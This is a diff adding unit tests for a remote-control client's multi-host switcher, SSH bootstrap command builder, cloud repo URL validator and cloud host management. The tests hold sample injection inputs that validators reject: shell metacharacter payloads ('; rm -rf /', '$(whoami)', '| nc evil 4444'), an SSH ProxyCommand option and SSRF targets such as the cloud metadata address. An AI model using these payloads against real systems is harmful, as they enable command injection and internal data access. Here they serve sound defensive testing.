@@ -13,6 +13,8 @@ import {
   RELAY_PROTOCOL_VERSION,
   applyTerminalPatch,
   buildDemoSessions,
+  buildFleetHosts,
+  buildSshBootstrapCommand,
   clearStoredSigningKey,
   computeLocalFanOut,
   createEmptyTerminalState,
@@ -26,6 +28,7 @@ import {
   isValidRelayUrl,
   mergeSurfaceUpdate,
   mergeTranscriptEntries,
+  normalizeCloudHost,
   normalizeHostCatalog,
   normalizeP256LowS,
   normalizeSurfaceDismiss,
@@ -33,12 +36,16 @@ import {
   normalizeTranscriptBatch,
   tierMeta,
   transitionDecisionGate,
+  validateCloudRepoUrl,
+  validateSshTarget,
 } from './remote-control-client.js';
 import {
   remoteControlView,
+  renderAddHostDialog,
   renderCardsStream,
   renderDecisionGateCard,
   renderHostBadge,
+  renderHostSwitcher,
   renderSessionStrip,
   renderSurfacesStream,
   renderTerminalPanel,
@@ -2445,5 +2452,364 @@ describe('Cloud Host metadata in HostCatalog', () => {
     const cmdEl = walk(cmdGate).find(n => (n.attrs.class || '').includes('ds-rc-gate-cmd'));
     expect(cmdEl).toBeDefined();
     expect(cmdEl!.textContent).toBe('Bash · cargo test --workspace');
+  });
+});
+
+describe('multi-host fleet switcher, SSH bootstrap, and Cloud Computer management', () => {
+  test('validateSshTarget accepts RFC-safe user@host and rejects shell injection vectors', () => {
+    expect(validateSshTarget('ani@dev-box.example.com')).toEqual({
+      ok: true,
+      target: 'ani@dev-box.example.com',
+      user: 'ani',
+      host: 'dev-box.example.com',
+    });
+    expect(validateSshTarget('deploy_1@192.0.2.10')).toMatchObject({ ok: true, target: 'deploy_1@192.0.2.10' });
+    expect(validateSshTarget('  ops@box-1.internal  ')).toMatchObject({ ok: true, target: 'ops@box-1.internal' });
+
+    const rejected = [
+      '',
+      '   ',
+      '-oProxyCommand=evil@host',
+      'ani@host; rm -rf /',
+      'ani@$(whoami).example.com',
+      '$(id)@example.com',
+      'ani@`id`.example.com',
+      "ani@host'quote",
+      'ani@host"double',
+      'ani@host | nc evil 4444',
+      'ani@host && id',
+      'ani host@example.com',
+      'ani@bad host.com',
+      'no-at-sign.example.com',
+      'a@b@example.com',
+      'ani@-leading-dash.com',
+      'ani@trailing-dash-.com',
+      'ani@double..dot.com',
+      'ani@.leading-dot.com',
+      'ani@host:22',
+      'ani@host/path',
+      'ani@999.0.0.1',
+      '.@host.com',
+      '..@host.com',
+    ];
+    for (const input of rejected) {
+      expect(validateSshTarget(input).ok).toBe(false);
+    }
+  });
+
+  test('buildSshBootstrapCommand returns shell-quoted command and rejects invalid label or relay URL', () => {
+    const ok = buildSshBootstrapCommand({
+      target: 'ani@box-1.example.com',
+      label: 'build box 1',
+      relayUrl: 'wss://relay.engram.example/ws',
+    });
+    expect(ok.ok).toBe(true);
+    expect(ok.command).toBe(
+      "scripts/edith-host-add.sh 'ani@box-1.example.com' --label 'build box 1' --relay 'wss://relay.engram.example/ws'",
+    );
+    expect(ok.cliCommand).toBe(
+      "engramd host-bootstrap 'ani@box-1.example.com' --label 'build box 1' --relay 'wss://relay.engram.example/ws'",
+    );
+
+    expect(buildSshBootstrapCommand({ target: 'ani@box; rm -rf /' }).ok).toBe(false);
+    expect(buildSshBootstrapCommand({ target: 'ani@box', label: 'bad;id' }).ok).toBe(false);
+    expect(buildSshBootstrapCommand({ target: 'ani@box', relayUrl: 'http://relay.example/ws' }).ok).toBe(false);
+    expect(buildSshBootstrapCommand({ target: 'ani@box', relayUrl: 'ws://relay.example/ws' }).ok).toBe(false);
+    expect(buildSshBootstrapCommand({ target: 'ani@box', relayUrl: 'wss://user:pass@relay.example/ws' }).ok).toBe(false);
+    expect(buildSshBootstrapCommand({ target: 'ani@box', relayUrl: 'wss://relay.example/ws?tok=1' }).ok).toBe(false);
+  });
+
+  test('validateCloudRepoUrl enforces HTTPS public hosts only', () => {
+    expect(validateCloudRepoUrl('')).toEqual({ ok: true, repoUrl: null });
+    expect(validateCloudRepoUrl('https://github.com/org/repo')).toEqual({
+      ok: true,
+      repoUrl: 'https://github.com/org/repo',
+    });
+    for (const bad of [
+      'http://github.com/org/repo',
+      'ssh://git@github.com/org/repo',
+      'file:///etc/passwd',
+      'https://user:pass@github.com/org/repo',
+      'https://localhost/repo',
+      'https://127.0.0.1/repo',
+      'https://10.0.0.5/repo',
+      'https://172.16.1.1/repo',
+      'https://192.168.1.5/repo',
+      'https://169.254.169.254/latest/meta-data',
+      'https://[::1]/repo',
+      'https://dev.local/repo',
+      'https://box.internal/repo',
+    ]) {
+      expect(validateCloudRepoUrl(bad).ok).toBe(false);
+    }
+  });
+
+  test('normalizeCloudHost whitelists fields, preserves multiline instructions, and rejects invalid rows', () => {
+    const host = normalizeCloudHost({
+      id: 'host-cloud-1',
+      label: 'Cloud Runner 1',
+      provider: 'cloudrun',
+      region: 'us-central1',
+      status: 'stopped',
+      relay_host_id: 'relay-abc',
+      repo_url: 'https://github.com/ani/engram',
+      idle_timeout_sec: 1800,
+      provisioning_mode: 'manual_docker',
+      instructions: 'docker run --rm -e EDITH_HOST_KIND=cloud \\\n  ghcr.io/ani/engram-host:latest',
+      apiToken: 'must-be-dropped',
+    });
+    expect(host).not.toBeNull();
+    expect(host!.hostKind).toBe('cloud');
+    expect(host!.relayHostId).toBe('relay-abc');
+    expect(host!.repoUrl).toBe('https://github.com/ani/engram');
+    expect(host!.provisioningMode).toBe('manual_docker');
+    expect(host!.instructions).toContain('docker run');
+    expect(host!.instructions).toContain('\n');
+    expect('apiToken' in (host as unknown as Record<string, unknown>)).toBe(false);
+
+    expect(normalizeCloudHost(null)).toBeNull();
+    expect(normalizeCloudHost({ id: '', label: 'x', provider: 'cloudrun' })).toBeNull();
+    expect(normalizeCloudHost({ id: 'h1', label: 'x', provider: 'unknown_provider' })).toBeNull();
+    expect(normalizeCloudHost({ id: 'h1', label: '', provider: 'linux' })).toBeNull();
+    expect(normalizeCloudHost({ id: 'h1', label: 'x', provider: 'mac', status: 'mystery' })?.status).toBe('stopped');
+  });
+
+  test('renderHostSwitcher renders icons, status dots, active state, and zero inline styles', () => {
+    const hosts = buildFleetHosts({
+      bindings: {
+        'dev-mac': { deviceId: 'dev-mac', label: 'Mac Studio', hostKind: 'mac', relayUrl: 'wss://relay.example/ws', routingId: '11'.repeat(32) },
+      },
+      cloudHosts: [
+        { id: 'ch-1', label: 'Cloud Box', provider: 'cloudrun', region: 'us-central1', status: 'running' },
+        { id: 'ssh-1', label: 'Debian Dev', provider: 'ssh_host', status: 'sleeping' },
+      ],
+      liveDeviceId: 'dev-mac',
+      connectionState: 'connected',
+      selectedHostId: 'dev-mac',
+    });
+    expect(hosts.map(h => h.id)).toEqual(['dev-mac', 'ch-1', 'ssh-1']);
+
+    const picked: string[] = [];
+    let added = 0;
+    const bar = renderHostSwitcher(hosts, 'dev-mac', {
+      onSelectHost: h => picked.push(h.id),
+      onAddHost: () => { added += 1; },
+    }) as unknown as MockElement;
+    const allNodes = walk(bar);
+    for (const el of allNodes) {
+      expect(el.getAttribute('style')).toBeNull();
+    }
+
+    const macChip = allNodes.find(n => n.getAttribute('data-host-id') === 'dev-mac')!;
+    const cloudChip = allNodes.find(n => n.getAttribute('data-host-id') === 'ch-1')!;
+    const sshChip = allNodes.find(n => n.getAttribute('data-host-id') === 'ssh-1')!;
+    expect(macChip.getAttribute('aria-pressed')).toBe('true');
+    expect(cloudChip.getAttribute('aria-pressed')).toBe('false');
+    expect(walk(macChip).some(n => n.getAttribute('data-icon') === 'command')).toBe(true);
+    expect(walk(cloudChip).some(n => n.getAttribute('data-icon') === 'cloud')).toBe(true);
+    expect(walk(sshChip).some(n => n.getAttribute('data-icon') === 'terminal')).toBe(true);
+    expect(walk(cloudChip).some(n => (n.attrs.class || '').includes('ds-rc-host-dot') && n.getAttribute('data-status') === 'running')).toBe(true);
+
+    cloudChip.dispatch('click');
+    allNodes.find(n => n.getAttribute('data-action') === 'add-host')!.dispatch('click');
+    expect(picked).toEqual(['ch-1']);
+    expect(added).toBe(1);
+  });
+
+  test('renderAddHostDialog exposes 3 accessible keyboard-navigable tabs, live SSH validation, and zero inline styles', () => {
+    const tabChanges: string[] = [];
+    const dialog = renderAddHostDialog({
+      initialTab: 'pair',
+      sshDraft: { target: 'ani@box.example.com', label: 'box-1', relayUrl: 'wss://relay.example/ws' },
+      state: {
+        cloudRunnerConfigured: false,
+        cloudHostsLoading: false,
+        cloudHostsError: '',
+        cloudHosts: [],
+        cloudInstructions: 'docker run --rm ghcr.io/ani/engram-host:latest',
+      },
+      onTabChange: t => tabChanges.push(t),
+    }) as unknown as MockElement;
+    const nodes = walk(dialog);
+    for (const el of nodes) {
+      expect(el.getAttribute('style')).toBeNull();
+    }
+
+    const tablist = nodes.find(n => n.getAttribute('role') === 'tablist');
+    expect(tablist).toBeDefined();
+    const tabs = nodes.filter(n => n.getAttribute('role') === 'tab');
+    const panels = nodes.filter(n => n.getAttribute('role') === 'tabpanel');
+    expect(tabs.length).toBe(3);
+    expect(panels.length).toBe(3);
+    expect(tabs[0].getAttribute('aria-selected')).toBe('true');
+    expect(panels[0].hidden).toBe(false);
+    expect(panels[1].hidden).toBe(true);
+
+    // ArrowRight moves Pair -> SSH
+    tabs[0].dispatch('keydown', { key: 'ArrowRight' });
+    expect(tabs[1].getAttribute('aria-selected')).toBe('true');
+    expect(panels[1].hidden).toBe(false);
+    expect(panels[0].hidden).toBe(true);
+    expect(tabChanges.at(-1)).toBe('ssh');
+
+    // Valid SSH draft renders copyable command
+    expect(panels[1].textContent).toContain('scripts/edith-host-add.sh');
+    expect(panels[1].textContent).toContain('engramd host-bootstrap');
+
+    // Injection attempt triggers inline validation error and hides command output
+    const targetInput = nodes.find(n => n.getAttribute('data-field') === 'ssh-target')!;
+    targetInput.value = 'ani@box; rm -rf /';
+    targetInput.dispatch('input');
+    expect(targetInput.getAttribute('aria-invalid')).toBe('true');
+    expect(panels[1].textContent).not.toContain('scripts/edith-host-add.sh');
+
+    // ArrowRight moves SSH -> Cloud, ArrowLeft moves back
+    tabs[1].dispatch('keydown', { key: 'ArrowRight' });
+    expect(tabs[2].getAttribute('aria-selected')).toBe('true');
+    expect(panels[2].hidden).toBe(false);
+    expect(panels[2].textContent).toContain('Cloud runner not configured');
+    expect(panels[2].textContent).toContain('docker run --rm ghcr.io/ani/engram-host:latest');
+    expect(panels[2].textContent).toContain('No cloud hosts yet');
+    tabs[2].dispatch('keydown', { key: 'ArrowLeft' });
+    expect(tabs[1].getAttribute('aria-selected')).toBe('true');
+  });
+
+  test('Cloud Computer CRUD handles runnerConfigured: false truthfully, wake/sleep/terminate, and API errors', async () => {
+    const requests: Array<{ url: string; method: string; csrf: string | null }> = [];
+    let nextStatus = 200;
+    const hostStore = new Map<string, Record<string, unknown>>();
+    const client = createRemoteControlClient({
+      apiFetch: async (url: string, init: RequestInit = {}) => {
+        const method = String(init.method || 'GET').toUpperCase();
+        const headers = (init.headers || {}) as Record<string, string>;
+        requests.push({ url, method, csrf: headers['X-Engram-Console'] || null });
+
+        if (nextStatus !== 200) {
+          return {
+            ok: false,
+            status: nextStatus,
+            json: async () => ({ error: nextStatus === 503 ? 'runner offline' : 'denied' }),
+          };
+        }
+        if (url === '/api/remote/hosts' && method === 'GET') {
+          return {
+            ok: true,
+            status: 200,
+            json: async () => ({ ok: true, runnerConfigured: false, hosts: [...hostStore.values()], pairedHosts: [] }),
+          };
+        }
+        if (url === '/api/remote/hosts' && method === 'POST') {
+          const body = JSON.parse(String(init.body || '{}'));
+          const created = {
+            id: 'ch-1',
+            label: body.label,
+            provider: body.provider,
+            region: body.region || 'us-central1',
+            status: 'stopped',
+            repoUrl: body.repoUrl || null,
+            provisioningMode: 'manual_docker',
+            instructions: 'docker run --rm ghcr.io/ani/engram-host:latest',
+          };
+          hostStore.set(created.id, created);
+          return {
+            ok: true,
+            status: 201,
+            json: async () => ({
+              ok: true,
+              runnerConfigured: false,
+              provisioningMode: 'manual_docker',
+              instructions: created.instructions,
+              host: created,
+            }),
+          };
+        }
+        if (url === '/api/remote/hosts/ch-1/wake' && method === 'POST') {
+          const updated = { ...hostStore.get('ch-1')!, status: 'running', message: 'Host woke up.' };
+          hostStore.set('ch-1', updated);
+          return { ok: true, status: 200, json: async () => ({ ok: true, runnerConfigured: true, host: updated, message: 'Host woke up.' }) };
+        }
+        if (url === '/api/remote/hosts/ch-1/sleep' && method === 'POST') {
+          const updated = { ...hostStore.get('ch-1')!, status: 'sleeping', message: 'Host sleeping.' };
+          hostStore.set('ch-1', updated);
+          return { ok: true, status: 200, json: async () => ({ ok: true, runnerConfigured: true, host: updated, message: 'Host sleeping.' }) };
+        }
+        if (url === '/api/remote/hosts/ch-1' && method === 'DELETE') {
+          hostStore.delete('ch-1');
+          return { ok: true, status: 200, json: async () => ({ ok: true, id: 'ch-1', terminated: true }) };
+        }
+        return { ok: false, status: 404, json: async () => ({}) };
+      },
+    });
+
+    // Initial fetch
+    const fetched = await client.fetchCloudHosts();
+    expect(fetched.ok).toBe(true);
+    expect(client.getState().cloudRunnerConfigured).toBe(false);
+    expect(client.getState().cloudHosts).toEqual([]);
+
+    // Create with runnerConfigured: false keeps truthful 'stopped' status + instructions
+    const created = await client.createCloudHost({
+      label: 'Build VM',
+      provider: 'cloudrun',
+      region: 'us-east1',
+      repoUrl: 'https://github.com/ani/engram',
+    });
+    expect(created.ok).toBe(true);
+    expect(created.runnerConfigured).toBe(false);
+    expect(created.host?.status).toBe('stopped');
+    expect(client.getState().cloudInstructions).toContain('docker run');
+    expect(client.getState().hosts.some(h => h.id === 'ch-1' && h.status === 'stopped')).toBe(true);
+
+    // Reject invalid repo URL before hitting network
+    const badCreate = await client.createCloudHost({ label: 'Bad', provider: 'cloudrun', repoUrl: 'http://localhost/x' });
+    expect(badCreate.ok).toBe(false);
+
+    // Wake -> Sleep -> Terminate
+    const woke = await client.wakeCloudHost('ch-1');
+    expect(woke.ok).toBe(true);
+    expect(client.getState().cloudHosts[0].status).toBe('running');
+
+    const slept = await client.sleepCloudHost('ch-1');
+    expect(slept.ok).toBe(true);
+    expect(client.getState().cloudHosts[0].status).toBe('sleeping');
+
+    // Render dialog with populated host and check Wake + Terminate buttons and zero inline styles
+    const dialog = renderAddHostDialog({
+      initialTab: 'cloud',
+      state: client.getState(),
+    }) as unknown as MockElement;
+    for (const el of walk(dialog)) expect(el.getAttribute('style')).toBeNull();
+    expect(dialog.textContent).toContain('Build VM');
+    expect(dialog.textContent).toContain('Sleeping');
+    expect(walk(dialog).some(n => n.getAttribute('data-action') === 'wake-cloud-host')).toBe(true);
+    expect(walk(dialog).some(n => n.getAttribute('data-action') === 'terminate-cloud-host')).toBe(true);
+
+    // Select cloud host without binding returns requiresPairing
+    const sel = await client.selectHost('ch-1');
+    expect(sel.ok).toBe(true);
+    expect(sel.requiresPairing).toBe(true);
+    expect(client.getState().selectedHostId).toBe('ch-1');
+
+    // Terminate removes host
+    const term = await client.terminateCloudHost('ch-1');
+    expect(term.ok).toBe(true);
+    expect(client.getState().cloudHosts).toEqual([]);
+    expect(client.getState().selectedHostId).toBeNull();
+
+    // Verify CSRF header sent on all mutating calls
+    for (const req of requests.filter(r => r.method !== 'GET')) {
+      expect(req.csrf).toBe('1');
+    }
+
+    // Graceful 401/403/503 errors
+    for (const status of [401, 403, 503]) {
+      nextStatus = status;
+      const errRes = await client.fetchCloudHosts();
+      expect(errRes.ok).toBe(false);
+      expect(errRes.status).toBe(status);
+      expect(client.getState().cloudHostsError.length).toBeGreaterThan(0);
+    }
+
+    client.dispose();
   });
 });
